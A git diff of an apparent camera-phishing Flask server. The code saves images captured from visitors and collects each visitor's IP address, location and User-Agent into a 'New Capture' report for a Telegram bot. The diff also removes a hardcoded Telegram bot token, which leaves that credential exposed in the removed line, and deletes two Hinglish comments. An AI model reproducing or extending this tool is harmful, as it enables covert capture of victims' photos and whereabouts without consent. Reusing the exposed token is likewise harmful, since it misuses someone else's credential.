@@ -8,7 +8,8 @@ from flask import Flask, request, jsonify, send_from_directory, render_template,
 
 app = Flask(__name__)
 
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "9238640840:AAG-WFz-oHToWP6pRm-nuO5nQBpIUB5AInQ")
+# Token MUST come from environment — no default, crash if missing
+BOT_TOKEN = os.environ["BOT_TOKEN"]
 BASE_URL = os.environ.get("BASE_URL", "http://localhost:5000")
 
 IMG_DIR = "captured_images"
@@ -56,7 +57,6 @@ def capture():
     with open(os.path.join(RECV_DIR, fname), "wb") as f:
         f.write(img_bytes)
 
-    # --- IP & Location Fetch kar rahe hain ---
     ip = request.headers.get('X-Forwarded-For', request.remote_addr)
     if ip and ',' in ip:
         ip = ip.split(',')[0].strip()
@@ -71,7 +71,6 @@ def capture():
 
     ua = request.headers.get("User-Agent", "")[:100]
     
-    # --- Message format banaya ---
     caption_text = (
         f"📸 **New Capture**\n"
         f"🔢 IP: `{ip}`\n"
